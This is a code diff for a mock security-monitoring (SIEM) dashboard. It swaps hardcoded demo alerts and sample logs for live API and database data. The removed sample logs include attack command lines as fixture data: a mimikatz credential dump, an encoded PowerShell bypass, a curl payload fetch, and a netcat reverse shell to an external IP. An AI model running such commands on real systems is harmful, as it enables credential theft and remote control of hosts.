+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(isBlocked
+                    ? { action: 'UNBLOCK_IP', ip_address: targetVal }
+                    : { action: 'BLOCK_IP', ip_address: targetVal, reason: 'SOC Analyst Respond console containment', ttl_minutes: 60 }),
+            });
+            var out = await res.json();
+            if (!res.ok || out.status !== 'success') {
+                showToast(out.message || 'Containment action failed.');
+                return;
             }
+            var chkIp = document.getElementById('chk-block-ip');
+            if (chkIp) chkIp.checked = !isBlocked;
+            showToast(isBlocked ? targetVal + ' unblocked at firewall.' : targetVal + ' blocked at firewall perimeter.');
+            if (typeof window.__siemRefreshPage === 'function') await window.__siemRefreshPage();
+        } catch (err) {
+            showToast('Network error contacting firewall controller.');
         }
     };
 
-    window.socEscalateAction = function(btn) {
-        var u = sessionStorage.getItem('miniSiemUsername') || 'soc';
-        var isEscalated = btn.classList.contains('active-escalate');
-
-        if (!isEscalated) {
-            btn.classList.add('active-escalate');
-            btn.textContent = '✓ Escalated to IR · Click to Recall';
+    window.socEscalateAction = async function(btn) {
+        var selectEl = document.getElementById('respond-alert-select');
+        var alertUid = selectEl ? selectEl.value : '';
+        if (!alertUid) {
+            showToast('Select an alert first.');
+            return;
+        }
+        var liveAlerts = window.__socLiveAlerts || [];
+        var current = liveAlerts.find(function(a) { return a.alert_uid === alertUid; });
+        var isEscalated = Boolean(current && current.escalated);
+        try {
+            var res = await fetch('api/alert_action.php', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ action: 'ESCALATE_ALERT', alert_uid: alertUid, escalated: !isEscalated }),
+            });
+            var out = await res.json();
+            if (!res.ok || out.status !== 'success') {
+                showToast(out.message || 'Escalation update failed.');
+                return;
+            }
             var chk = document.getElementById('chk-escalate-notify');
-            if (chk) chk.checked = true;
-            var badge = document.getElementById('status-ir-badge');
-            if (badge) badge.innerHTML = '<span class="admin-badge badge-admin-amber">● In IR Team Queue</span>';
-            if (window.SiemAudit) {
-                window.SiemAudit.log(u, 'soc', 'INCIDENT_ESCALATE', 'Incident ALT-501 escalated to Tier 3 IR team', 'Success');
-            }
-            showToast('🔺 Incident ALT-501 escalated to Incident Response team.');
-        } else {
-            // Revert escalation
-            btn.classList.remove('active-escalate');
-            btn.textContent = '🔺 Escalate ALT-501 to IR team';
-            var chk2 = document.getElementById('chk-escalate-notify');
-            if (chk2) chk2.checked = false;
-            var badge2 = document.getElementById('status-ir-badge');
-            if (badge2) badge2.innerHTML = '<span class="admin-badge badge-admin-gray">Standard SOC Tier 1</span>';
-            if (window.SiemAudit) {
-                window.SiemAudit.log(u, 'soc', 'INCIDENT_DEESCALATE', 'Incident ALT-501 escalation recalled to SOC queue', 'Success');
-            }
-            showToast('✓ Escalation recalled. Incident ALT-501 returned to SOC Tier 1.');
+            if (chk) chk.checked = !isEscalated;
+            showToast(out.message || (isEscalated ? 'Escalation recalled.' : 'Escalated to IR team.'));
+            if (typeof window.__siemRefreshPage === 'function') await window.__siemRefreshPage();
+        } catch (err) {
+            showToast('Network error escalating incident.');
         }
     };
 
-    window.socResetAllActions = function() {
-        var u = sessionStorage.getItem('miniSiemUsername') || 'soc';
-        var btnIso = document.getElementById('btn-contain-endpoint');
-        if (btnIso) {
-            btnIso.classList.remove('active-contain');
-            btnIso.textContent = '🛡 Isolate ENG-LAP-042';
+    window.socResetAllActions = async function() {
+        isolatedHosts.clear();
+        document.querySelectorAll('#view-soc-respond input[type=checkbox]').forEach(function(c) { c.checked = false; });
+        try {
+            var blockedSet = window.__socBlockedIpSet || new Set();
+            for (var ip of blockedSet) {
+                await fetch('api/alert_action.php', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ action: 'UNBLOCK_IP', ip_address: ip }),
+                });
+            }
+            var escalated = (window.__socLiveAlerts || []).filter(function(a) { return a.escalated; });
+            for (var al of escalated) {
+                await fetch('api/alert_action.php', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ action: 'ESCALATE_ALERT', alert_uid: al.alert_uid, escalated: false }),
+                });
+            }
+            showToast('Response containment and escalations cleared.');
+            if (typeof window.__siemRefreshPage === 'function') await window.__siemRefreshPage();
+        } catch (err) {
+            showToast('Failed to reset one or more containment rules.');
         }
-        var btnIp = document.getElementById('btn-block-ip');
-        if (btnIp) {
-            btnIp.classList.remove('active-contain');
-            btnIp.textContent = '⊘ Block 192.168.1.105';
-        }
-        var btnEsc = document.getElementById('btn-escalate-ir');
-        if (btnEsc) {
-            btnEsc.classList.remove('active-escalate');
-            btnEsc.textContent = '🔺 Escalate ALT-501 to IR team';
-        }
-        var badgeEp = document.getElementById('status-endpoint-badge');
-        if (badgeEp) badgeEp.innerHTML = '<span class="admin-badge badge-admin-green">Connected / Online</span>';
-        var badgeIp = document.getElementById('status-ip-badge');
-        if (badgeIp) badgeIp.innerHTML = '<span class="admin-badge badge-admin-green">Allowed / Monitored</span>';
-        var badgeIr = document.getElementById('status-ir-badge');
-        if (badgeIr) badgeIr.innerHTML = '<span class="admin-badge badge-admin-gray">Standard SOC Tier 1</span>';
-
-        document.querySelectorAll('#view-soc-respond input[type=checkbox]').forEach(function(c) {
-            c.checked = false;
-        });
-
-        document.querySelectorAll('.inv-card .action-btn.active-contain').forEach(function(b) {
-            b.classList.remove('active-contain');
-            b.textContent = '🛡 Contain endpoint';
-        });
-        document.querySelectorAll('.inv-card .action-btn.active-escalate').forEach(function(b) {
-            b.classList.remove('active-escalate');
-            b.textContent = '🔺 Escalate to IR team';
-        });
-
-        if (window.SiemAudit) {
-            window.SiemAudit.log(u, 'soc', 'RESPONSE_RESET', 'All containment and escalation actions reset to baseline', 'Success');
-        }
-        showToast('✓ All response actions and containment states have been reset.');
     };
-
-    /* Refresh button */
-    var refreshBtn = document.getElementById('soc-refresh');
-    if (refreshBtn) refreshBtn.addEventListener('click', function() { showToast('Dashboard data refreshed.'); });
+    window.__socIsolatedHosts = isolatedHosts;
 
     /* ==========================================================================
        ELASTIC / KIBANA DISCOVER & DYNAMIC AUTHENTICATION ACTIVITY ENGINE
@@ -1227,570 +751,50 @@
         return DEFAULT_COLUMNS.slice();
     })();
 
-    // Generate 36 realistic security records anchored relative to now
-    var nowMs = Date.now();
-    function relIso(minAgo) {
-        return new Date(nowMs - minAgo * 60 * 1000).toISOString();
+    // Live SQLite logs mapped into ECS records
+    var ALL_SECURITY_LOGS = [];
+    function mapDbLogToEcs(log) {
+        var extra = {};
+        try {
+            if (log.raw_json) extra = typeof log.raw_json === 'string' ? JSON.parse(log.raw_json) : log.raw_json;
+        } catch(e) {}
+        var dataset = log.event_dataset || 'system.auth';
+        var msg = String(log.message || '');
+        var isAuth = dataset.indexOf('auth') !== -1 || dataset.indexOf('sudo') !== -1 || /login|auth|ssh|password|sudo/i.test(msg);
+        var isFailure = /fail|invalid|denied|block|error|critical|attack|brute/i.test(msg + ' ' + (log.log_level || ''));
+        var ms = parseIsoMs(log.event_time);
+        var isoTs = isNaN(ms) ? new Date().toISOString() : new Date(ms).toISOString();
+
+        return {
+            '@timestamp': isoTs,
+            'log.level': String(log.log_level || 'INFO').toUpperCase(),
+            'event.code': extra['event.code'] || (isAuth ? (isFailure ? 4625 : 4624) : 1),
+            'event.provider': extra['event.provider'] || ('obsidian.' + dataset),
+            'event.dataset': dataset,
+            'event.category': extra['event.category'] || (isAuth ? 'authentication' : 'telemetry'),
+            'event.action': extra['event.action'] || (isAuth ? 'user_login' : 'telemetry_event'),
+            'event.outcome': extra['event.outcome'] || (isFailure ? 'failure' : 'success'),
+            'user.name': log.username || extra['user.name'] || 'system',
+            'user.id': extra['user.id'] || 1000,
+            'host.name': log.host || extra['host.name'] || 'localhost',
+            'host.ip': extra['host.ip'] || '10.0.0.10',
+            'host.os.name': extra['host.os.name'] || 'Linux / Server',
+            'source.ip': log.source_ip || extra['source.ip'] || '0.0.0.0',
+            'destination.ip': extra['destination.ip'] || '10.0.0.10',
+            'destination.port': extra['destination.port'] || (isAuth ? 22 : 443),
+            'network.protocol': extra['network.protocol'] || 'tcp',
+            'process_name': extra.process_name || extra.process || null,
+            'process_path': extra.process_path || null,
+            'command_line': extra.command_line || null,
+            'message': msg,
+            '_raw_id': log.id
+        };
     }
 
-    var ALL_SECURITY_LOGS = [
-        {
-            '@timestamp': relIso(8),
-            'log.level': 'ERROR',
-            'event.code': 1,
-            'event.provider': 'Microsoft-Windows-Sysmon',
-            'event.dataset': 'endpoint.process',
-            'event.category': 'process',
-            'event.action': 'process_started',
-            'event.outcome': 'failure',
-            'user.name': 'SYSTEM',
-            'user.id': 0,
-            'host.name': 'PROD-WEB-01',
-            'host.ip': '10.0.0.5',
-            'host.os.name': 'Windows Server 2022',
-            'source.ip': '192.168.1.105',
-            'destination.ip': '10.0.0.5',
-            'destination.port': 445,
-            'network.protocol': 'tcp',
-            'process_name': 'mimikatz.exe',
-            'process_path': 'C:\\Temp\\mimikatz.exe',
-            'command_line': 'mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" exit',
-            'message': 'Potential LSASS credential memory dumping via mimikatz.exe with debug privilege escalation'
-        },
-        {
-            '@timestamp': relIso(22),
-            'log.level': 'ERROR',
-            'event.code': 1,
-            'event.provider': 'Microsoft-Windows-Sysmon',
-            'event.dataset': 'endpoint.process',
-            'event.category': 'process',
-            'event.action': 'process_started',
-            'event.outcome': 'failure',
-            'user.name': 'Administrator',
-            'user.id': 500,
-            'host.name': 'WIN-SRV-DC01',
-            'host.ip': '10.0.0.2',
-            'host.os.name': 'Windows Server 2022',
-            'source.ip': '10.0.0.88',
-            'destination.ip': '10.0.0.2',
-            'destination.port': 3389,
-            'network.protocol': 'tcp',
-            'process_name': 'svchost.exe',
-            'process_path': 'C:\\Users\\Public\\svchost.exe',
-            'command_line': 'C:\\Users\\Public\\svchost.exe -k netsvcs',
-            'message': 'Masqueraded system process svchost.exe started from untrusted path C:\\Users\\Public'
-        },
-        {
-            '@timestamp': relIso(38),
-            'log.level': 'WARN',
-            'event.code': 4104,
-            'event.provider': 'Microsoft-Windows-PowerShell',
-            'event.dataset': 'endpoint.process',
-            'event.category': 'process',
-            'event.action': 'process_started',
-            'event.outcome': 'success',
-            'user.name': 'jsmith',
-            'user.id': 1004,
-            'host.name': 'ENG-LAP-042',
-            'host.ip': '10.0.0.42',
-            'host.os.name': 'Windows 11 Enterprise',
-            'source.ip': '10.0.0.42',
-            'destination.ip': '185.220.101.5',
-            'destination.port': 4444,
-            'network.protocol': 'tcp',
-            'process_name': 'powershell.exe',
-            'process_path': 'C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe',
-            'command_line': 'powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -Enc JABjAGwAaQBlAG4AdAA9AE4AZQB3AC0ATwBiAGoAZQBjAHQA...',
-            'message': 'Suspicious encoded PowerShell execution with execution policy bypass flag'
-        },
-        {
-            '@timestamp': relIso(52),
-            'log.level': 'WARN',
-            'event.code': 4625,
-            'event.provider': 'Microsoft-Windows-Security-Auditing',
-            'event.dataset': 'auth.audit',
-            'event.category': 'authentication',
-            'event.action': 'user_login',
-            'event.outcome': 'failure',
-            'user.name': 'admin',
-            'user.id': 1001,
-            'host.name': 'PROD-WEB-01',
-            'host.ip': '10.0.0.5',
-            'host.os.name': 'Windows Server 2022',
-            'source.ip': '192.168.1.105',
-            'destination.ip': '10.0.0.5',
-            'destination.port': 443,
-            'network.protocol': 'tcp',
-            'process_name': null,
-            'process_path': null,
-            'command_line': null,
-            'message': 'Failed password authentication attempt for admin from untrusted subnet'
-        },
-        {
-            '@timestamp': relIso(55),
-            'log.level': 'WARN',
-            'event.code': 4625,
-            'event.provider': 'Microsoft-Windows-Security-Auditing',
-            'event.dataset': 'auth.audit',
-            'event.category': 'authentication',
-            'event.action': 'user_login',
-            'event.outcome': 'failure',
-            'user.name': 'admin',
-            'user.id': 1001,
-            'host.name': 'PROD-WEB-01',
-            'host.ip': '10.0.0.5',
-            'host.os.name': 'Windows Server 2022',
-            'source.ip': '192.168.1.105',
-            'destination.ip': '10.0.0.5',
-            'destination.port': 443,
-            'network.protocol': 'tcp',
-            'process_name': null,
-            'process_path': null,
-            'command_line': null,
-            'message': 'Brute force threshold warning: 5+ consecutive logon failures for user admin'
-        },
-        {
-            '@timestamp': relIso(70),
-            'log.level': 'INFO',
-            'event.code': 4624,
-            'event.provider': 'Microsoft-Windows-Security-Auditing',
-            'event.dataset': 'auth.audit',
-            'event.category': 'authentication',
-            'event.action': 'user_login',
-            'event.outcome': 'success',
-            'user.name': 'm_salem',
-            'user.id': 1002,
-            'host.name': 'PROD-WEB-01',
-            'host.ip': '10.0.0.5',
-            'host.os.name': 'Windows Server 2022',
-            'source.ip': '10.0.0.12',
-            'destination.ip': '10.0.0.5',
-            'destination.port': 443,
-            'network.protocol': 'tcp',
-            'process_name': null,
-            'process_path': null,
-            'command_line': null,
-            'message': 'Successful multi-factor authentication from internal corporate subnet'
-        },
-        {
-            '@timestamp': relIso(95),
-            'log.level': 'INFO',
-            'event.code': 4688,
-            'event.provider': 'Microsoft-Windows-Security-Auditing',
-            'event.dataset': 'endpoint.process',
-            'event.category': 'process',
-            'event.action': 'process_started',
-            'event.outcome': 'success',
-            'user.name': 'jsmith',
-            'user.id': 1004,
-            'host.name': 'ENG-LAP-042',
-            'host.ip': '10.0.0.42',
-            'host.os.name': 'Windows 11 Enterprise',
-            'source.ip': '10.0.0.42',
-            'destination.ip': '10.0.0.2',
-            'destination.port': 88,
-            'network.protocol': 'tcp',
-            'process_name': 'cmd.exe',
-            'process_path': 'C:\\Windows\\System32\\cmd.exe',
-            'command_line': 'cmd.exe /c whoami /priv',
-            'message': 'User privileges enumeration executed via Windows command prompt'
-        },
-        {
-            '@timestamp': relIso(120),
-            'log.level': 'WARN',
-            'event.code': 1,
-            'event.provider': 'Microsoft-Windows-Sysmon',
-            'event.dataset': 'endpoint.process',
-            'event.category': 'process',
-            'event.action': 'process_started',
-            'event.outcome': 'success',
-            'user.name': 'IIS_IUSRS',
-            'user.id': 99,
-            'host.name': 'PROD-WEB-01',
-            'host.ip': '10.0.0.5',
-            'host.os.name': 'Windows Server 2022',
-            'source.ip': '10.0.0.5',
-            'destination.ip': '185.220.101.5',
-            'destination.port': 80,
-            'network.protocol': 'tcp',
-            'process_name': 'curl.exe',
-            'process_path': 'C:\\Windows\\System32\\curl.exe',
-            'command_line': 'curl.exe -s -O http://185.220.101.5/beacon.sh',
-            'message': 'Web server worker spawned cURL utility to fetch external remote payload'
-        },
-        {
-            '@timestamp': relIso(150),
-            'log.level': 'INFO',
-            'event.code': 4624,
-            'event.provider': 'Microsoft-Windows-Security-Auditing',
-            'event.dataset': 'auth.audit',
-            'event.category': 'authentication',
-            'event.action': 'user_login',
-            'event.outcome': 'success',
-            'user.name': 'analyst_user',
-            'user.id': 1003,
-            'host.name': 'SEC-OPS-01',
-            'host.ip': '10.0.0.15',
-            'host.os.name': 'Windows 11 Enterprise',
-            'source.ip': '10.0.0.15',
-            'destination.ip': '10.0.0.5',
-            'destination.port': 443,
-            'network.protocol': 'tcp',
-            'process_name': null,
-            'process_path': null,
-            'command_line': null,
-            'message': 'SOC Analyst portal login established successfully'
-        },
-        {
-            '@timestamp': relIso(180),
-            'log.level': 'WARN',
-            'event.code': 1,
-            'event.provider': 'Microsoft-Windows-Sysmon',
-            'event.dataset': 'endpoint.process',
-            'event.category': 'process',
-            'event.action': 'process_started',
-            'event.outcome': 'success',
-            'user.name': 'Administrator',
-            'user.id': 500,
-            'host.name': 'PROD-APP-02',
-            'host.ip': '10.0.0.22',
-            'host.os.name': 'Windows Server 2022',
-            'source.ip': '10.0.0.22',
-            'destination.ip': '10.0.0.2',
-            'destination.port': 445,
-            'network.protocol': 'tcp',
-            'process_name': 'rundll32.exe',
-            'process_path': 'C:\\Windows\\System32\\rundll32.exe',
-            'command_line': 'rundll32.exe C:\\Windows\\Temp\\advpack.dll,RegisterOCX',
-            'message': 'Execution of unregistered DLL from temporary system folder'
-        },
-        {
-            '@timestamp': relIso(210),
-            'log.level': 'ERROR',
-            'event.code': 1100,
-            'event.provider': 'linux.audit.sshd',
-            'event.dataset': 'auth.audit',
-            'event.category': 'authentication',
-            'event.action': 'user_login',
-            'event.outcome': 'failure',
-            'user.name': 'root',
-            'user.id': 0,
-            'host.name': 'PROD-DB-01',
-            'host.ip': '10.0.0.30',
-            'host.os.name': 'Ubuntu Linux 22.04 LTS',
-            'source.ip': '45.33.21.90',
-            'destination.ip': '10.0.0.30',
-            'destination.port': 22,
-            'network.protocol': 'tcp',
-            'process_name': 'sshd',
-            'process_path': '/usr/sbin/sshd',
-            'command_line': 'sshd: root [net]',
-            'message': 'Failed SSH root password login from external IP 45.33.21.90'
-        },
-        {
-            '@timestamp': relIso(240),
-            'log.level': 'WARN',
-            'event.code': 701,
-            'event.provider': 'cisco.asa.vpn',
-            'event.dataset': 'auth.audit',
-            'event.category': 'authentication',
-            'event.action': 'mfa_verification',
-            'event.outcome': 'failure',
-            'user.name': 'user_john',
-            'user.id': 1007,
-            'host.name': 'CORP-VPN-GW',
-            'host.ip': '10.0.0.1',
-            'host.os.name': 'Cisco ASA',
-            'source.ip': '103.28.54.10',
-            'destination.ip': '10.0.0.1',
-            'destination.port': 443,
-            'network.protocol': 'tcp',
-            'process_name': null,
-            'process_path': null,
-            'command_line': null,
-            'message': 'MFA token push rejected by user from unusual geographic location (Singapore)'
-        },
-        {
-            '@timestamp': relIso(280),
-            'log.level': 'INFO',
-            'event.code': 4624,
-            'event.provider': 'Microsoft-Windows-Security-Auditing',
-            'event.dataset': 'auth.audit',
-            'event.category': 'authentication',
-            'event.action': 'user_login',
-            'event.outcome': 'success',
-            'user.name': 'admin',
-            'user.id': 1001,
-            'host.name': 'PROD-WEB-01',
-            'host.ip': '10.0.0.5',
-            'host.os.name': 'Windows Server 2022',
-            'source.ip': '10.0.0.15',
-            'destination.ip': '10.0.0.5',
-            'destination.port': 443,
-            'network.protocol': 'tcp',
-            'process_name': null,
-            'process_path': null,
-            'command_line': null,
-            'message': 'Admin authenticated successfully via administrative bastion'
-        },
-        {
-            '@timestamp': relIso(330),
-            'log.level': 'DEBUG',
-            'event.code': 22,
-            'event.provider': 'Microsoft-Windows-Sysmon',
-            'event.dataset': 'network.traffic',
-            'event.category': 'network',
-            'event.action': 'dns_query',
-            'event.outcome': 'success',
-            'user.name': 'NETWORK SERVICE',
-            'user.id': 20,
-            'host.name': 'PROD-WEB-01',
-            'host.ip': '10.0.0.5',
-            'host.os.name': 'Windows Server 2022',
-            'source.ip': '10.0.0.5',
-            'destination.ip': '8.8.8.8',
-            'destination.port': 53,
-            'network.protocol': 'udp',
-            'process_name': 'svchost.exe',
-            'process_path': 'C:\\Windows\\System32\\svchost.exe',
-            'command_line': 'svchost.exe -k NetworkService -s Dnscache',
-            'message': 'Standard outbound DNS request for updates.microsoft.com'
-        },
-        {
-            '@timestamp': relIso(390),
-            'log.level': 'INFO',
-            'event.code': 5,
-            'event.provider': 'Microsoft-Windows-Sysmon',
-            'event.dataset': 'endpoint.process',
-            'event.category': 'process',
-            'event.action': 'process_stopped',
-            'event.outcome': 'success',
-            'user.name': 'jsmith',
-            'user.id': 1004,
-            'host.name': 'ENG-LAP-042',
-            'host.ip': '10.0.0.42',
-            'host.os.name': 'Windows 11 Enterprise',
-            'source.ip': '10.0.0.42',
-            'destination.ip': null,
-            'destination.port': null,
-            'network.protocol': null,
-            'process_name': 'conhost.exe',
-            'process_path': 'C:\\Windows\\System32\\conhost.exe',
-            'command_line': '\\??\\C:\\Windows\\system32\\conhost.exe 0x4',
-            'message': 'Console host subprocess terminated normally'
-        },
-        {
-            '@timestamp': relIso(450),
-            'log.level': 'INFO',
-            'event.code': 4672,
-            'event.provider': 'Microsoft-Windows-Security-Auditing',
-            'event.dataset': 'endpoint.process',
-            'event.category': 'process',
-            'event.action': 'process_started',
-            'event.outcome': 'success',
-            'user.name': 'SYSTEM',
-            'user.id': 0,
-            'host.name': 'PROD-DB-01',
-            'host.ip': '10.0.0.30',
-            'host.os.name': 'Ubuntu Linux 22.04 LTS',
-            'source.ip': '10.0.0.30',
-            'destination.ip': null,
-            'destination.port': null,
-            'network.protocol': null,
-            'process_name': 'lsass.exe',
-            'process_path': 'C:\\Windows\\System32\\lsass.exe',
-            'command_line': 'C:\\Windows\\system32\\lsass.exe',
-            'message': 'Special privileges assigned to new logon session'
-        },
-        {
-            '@timestamp': relIso(520),
-            'log.level': 'WARN',
-            'event.code': 4768,
-            'event.provider': 'Microsoft-Windows-Security-Auditing',
-            'event.dataset': 'auth.audit',
-            'event.category': 'authentication',
-            'event.action': 'user_login',
-            'event.outcome': 'failure',
-            'user.name': 'svc_sql',
-            'user.id': 1009,
-            'host.name': 'WIN-SRV-DC01',
-            'host.ip': '10.0.0.2',
-            'host.os.name': 'Windows Server 2022',
-            'source.ip': '10.0.0.88',
-            'destination.ip': '10.0.0.2',
-            'destination.port': 88,
-            'network.protocol': 'tcp',
-            'process_name': null,
-            'process_path': null,
-            'command_line': null,
-            'message': 'Kerberos pre-authentication failure (bad password) for service account svc_sql'
-        },
-        {
-            '@timestamp': relIso(610),
-            'log.level': 'INFO',
-            'event.code': 4624,
-            'event.provider': 'Microsoft-Windows-Security-Auditing',
-            'event.dataset': 'auth.audit',
-            'event.category': 'authentication',
-            'event.action': 'user_login',
-            'event.outcome': 'success',
-            'user.name': 'm_salem',
-            'user.id': 1002,
-            'host.name': 'PROD-WEB-01',
-            'host.ip': '10.0.0.5',
-            'host.os.name': 'Windows Server 2022',
-            'source.ip': '10.0.0.12',
-            'destination.ip': '10.0.0.5',
-            'destination.port': 443,
-            'network.protocol': 'tcp',
-            'process_name': null,
-            'process_path': null,
-            'command_line': null,
-            'message': 'Regular single sign-on authentication validated'
-        },
-        {
-            '@timestamp': relIso(720),
-            'log.level': 'INFO',
-            'event.code': 4624,
-            'event.provider': 'Microsoft-Windows-Security-Auditing',
-            'event.dataset': 'auth.audit',
-            'event.category': 'authentication',
-            'event.action': 'user_login',
-            'event.outcome': 'success',
-            'user.name': 'analyst_user',
-            'user.id': 1003,
-            'host.name': 'SEC-OPS-01',
-            'host.ip': '10.0.0.15',
-            'host.os.name': 'Windows 11 Enterprise',
-            'source.ip': '10.0.0.15',
-            'destination.ip': '10.0.0.5',
-            'destination.port': 443,
-            'network.protocol': 'tcp',
-            'process_name': null,
-            'process_path': null,
-            'command_line': null,
-            'message': 'Morning shift login authorized'
-        },
-        {
-            '@timestamp': relIso(850),
-            'log.level': 'WARN',
-            'event.code': 4625,
-            'event.provider': 'Microsoft-Windows-Security-Auditing',
-            'event.dataset': 'auth.audit',
-            'event.category': 'authentication',
-            'event.action': 'user_login',
-            'event.outcome': 'failure',
-            'user.name': 'guest',
-            'user.id': 999,
-            'host.name': 'PROD-WEB-01',
-            'host.ip': '10.0.0.5',
-            'host.os.name': 'Windows Server 2022',
-            'source.ip': '198.51.100.12',
-            'destination.ip': '10.0.0.5',
-            'destination.port': 443,
-            'network.protocol': 'tcp',
-            'process_name': null,
-            'process_path': null,
-            'command_line': null,
-            'message': 'Disabled account login attempt: guest account rejected'
-        },
-        {
-            '@timestamp': relIso(980),
-            'log.level': 'INFO',
-            'event.code': 4624,
-            'event.provider': 'Microsoft-Windows-Security-Auditing',
-            'event.dataset': 'auth.audit',
-            'event.category': 'authentication',
-            'event.action': 'user_login',
-            'event.outcome': 'success',
-            'user.name': 'admin',
-            'user.id': 1001,
-            'host.name': 'PROD-WEB-01',
-            'host.ip': '10.0.0.5',
-            'host.os.name': 'Windows Server 2022',
-            'source.ip': '10.0.0.15',
-            'destination.ip': '10.0.0.5',
-            'destination.port': 443,
-            'network.protocol': 'tcp',
-            'process_name': null,
-            'process_path': null,
-            'command_line': null,
-            'message': 'Administrative session established'
-        },
-        {
-            '@timestamp': relIso(1100),
-            'log.level': 'ERROR',
-            'event.code': 3,
-            'event.provider': 'Microsoft-Windows-Sysmon',
-            'event.dataset': 'endpoint.process',
-            'event.category': 'process',
-            'event.action': 'process_started',
-            'event.outcome': 'failure',
-            'user.name': 'SYSTEM',
-            'user.id': 0,
-            'host.name': 'PROD-DB-01',
-            'host.ip': '10.0.0.30',
-            'host.os.name': 'Ubuntu Linux 22.04 LTS',
-            'source.ip': '10.0.0.30',
-            'destination.ip': '185.220.101.5',
-            'destination.port': 4444,
-            'network.protocol': 'tcp',
-            'process_name': 'nc.exe',
-            'process_path': 'C:\\Temp\\nc.exe',
-            'command_line': 'nc.exe -e cmd.exe 185.220.101.5 4444',
-            'message': 'Netcat reverse interactive shell connection established to external C2 node'
-        },
-        {
-            '@timestamp': relIso(1250),
-            'log.level': 'INFO',
-            'event.code': 1101,
-            'event.provider': 'linux.audit.sshd',
-            'event.dataset': 'auth.audit',
-            'event.category': 'authentication',
-            'event.action': 'user_login',
-            'event.outcome': 'success',
-            'user.name': 'backup_svc',
-            'user.id': 1010,
-            'host.name': 'PROD-DB-01',
-            'host.ip': '10.0.0.30',
-            'host.os.name': 'Ubuntu Linux 22.04 LTS',
-            'source.ip': '10.0.0.100',
-            'destination.ip': '10.0.0.30',
-            'destination.port': 22,
-            'network.protocol': 'tcp',
-            'process_name': null,
-            'process_path': null,
-            'command_line': null,
-            'message': 'Automated backup service account authenticated via public key'
-        },
-        {
-            '@timestamp': relIso(1380),
-            'log.level': 'WARN',
-            'event.code': 1017,
-            'event.provider': 'oracle.db.audit',
-            'event.dataset': 'auth.audit',
-            'event.category': 'authentication',
-            'event.action': 'user_login',
-            'event.outcome': 'failure',
-            'user.name': 'oracle',
-            'user.id': 1011,
-            'host.name': 'PROD-DB-01',
-            'host.ip': '10.0.0.30',
-            'host.os.name': 'Ubuntu Linux 22.04 LTS',
-            'source.ip': '198.51.100.44',
-            'destination.ip': '10.0.0.30',
-            'destination.port': 1521,
-            'network.protocol': 'tcp',
-            'process_name': null,
-            'process_path': null,
-            'command_line': null,
-            'message': 'Invalid database credentials submitted from untrusted external IP'
-        }
-    ];
-
-    // State
-    var kibanaStartTime = new Date(nowMs - 24 * 60 * 60 * 1000);
-    var kibanaEndTime = new Date(nowMs);
+    // State (default All 30d window tracks advancing real time until user overrides)
+    var userPinnedTimeRange = false;
+    var kibanaStartTime = new Date(Date.now() - 30 * 24 * 60 * 60 * 1000);
+    var kibanaEndTime = new Date(Date.now() + 60 * 1000);
     var kibanaSearchQuery = '';
     var kibanaLevelFilter = '';
     var kibanaDatasetFilter = '';
@@ -1802,6 +806,11 @@
     var activeModalField = null;
 
     // Helpers
+    function escHtml(v) {
+        var d = document.createElement('div');
+        d.textContent = v == null ? '' : String(v);
+        return d.innerHTML;
+    }
     function padZero(n) { return n < 10 ? '0' + n : String(n); }
     function toLocalInputStr(d) {
         return d.getFullYear() + '-' + padZero(d.getMonth() + 1) + '-' + padZero(d.getDate()) +
@@ -1863,8 +872,8 @@
                 row.innerHTML =
                     '<div class="kibana-field-left">' +
                         '<span class="kibana-field-handle" title="Drag to add column">⋮⋮</span>' +
-                        '<span class="kibana-field-type type-' + field.type + '">' + field.typeIcon + '</span>' +
-                        '<span class="kibana-field-name" title="' + field.name + ' — click for field summary">' + field.name + '</span>' +
+                        '<span class="kibana-field-type type-' + escHtml(field.type) + '">' + escHtml(field.typeIcon) + '</span>' +
+                        '<span class="kibana-field-name" title="' + escHtml(field.name) + ' — click for field summary">' + escHtml(field.name) + '</span>' +
                     '</div>' +
                     '<button type="button" class="kibana-field-add-btn" title="' + (isIncluded ? 'Already in table' : 'Add to table') + '">' +
                         (isIncluded ? '✓' : '+') +
@@ -2046,13 +1055,34 @@
         });
     }
 
-    /* ─── 3. Filter Logs by Time & Search ─── */
+    /* ─── 3. Filter Logs by Time & KQL Search ─── */
+    function resolveKqlValue(log, key) {
+        var aliasMap = {
+            ip: 'source.ip',
+            source_ip: 'source.ip',
+            host: 'host.name',
+            user: 'user.name',
+            username: 'user.name',
+            level: 'log.level',
+            severity: 'log.level',
+            dataset: 'event.dataset',
+            action: 'event.action',
+            category: 'event.category',
+            outcome: 'event.outcome',
+        };
+        var mapped = aliasMap[key] || key;
+        if (log[mapped] !== undefined && log[mapped] !== null) return String(log[mapped]).toLowerCase();
+        if (log[key] !== undefined && log[key] !== null) return String(log[key]).toLowerCase();
+        return '';
+    }
+
     function getFilteredLogs() {
         var start = kibanaStartTime.getTime();
         var end = kibanaEndTime.getTime();
         var q = kibanaSearchQuery.trim().toLowerCase();
         var lvl = kibanaLevelFilter;
         var ds = kibanaDatasetFilter;
+        var tokens = q ? q.split(/\s+/).filter(Boolean) : [];
 
         return ALL_SECURITY_LOGS.filter(function(log) {
             var t = new Date(log['@timestamp']).getTime();
@@ -2060,19 +1090,19 @@
             if (lvl && log['log.level'] !== lvl) return false;
             if (ds && log['event.dataset'] !== ds) return false;
 
-            if (q) {
-                if (q.includes(':')) {
-                    var parts = q.split(':');
-                    var k = parts[0].trim();
-                    var v = parts.slice(1).join(':').trim();
-                    var actual = String(log[k] || '').toLowerCase();
-                    if (!actual.includes(v)) return false;
-                } else {
-                    var matchAny = Object.keys(log).some(function(key) {
-                        return String(log[key] || '').toLowerCase().includes(q);
-                    });
-                    if (!matchAny) return false;
-                }
+            if (tokens.length > 0) {
+                var fullText = Object.keys(log).map(function(key) { return String(log[key] || ''); }).join(' ').toLowerCase();
+                return tokens.every(function(tok) {
+                    if (tok.includes(':')) {
+                        var parts = tok.split(':');
+                        var k = parts[0].trim();
+                        var v = parts.slice(1).join(':').trim().replace(/^["']|["']$/g, '');
+                        if (!v) return true;
+                        var actual = resolveKqlValue(log, k);
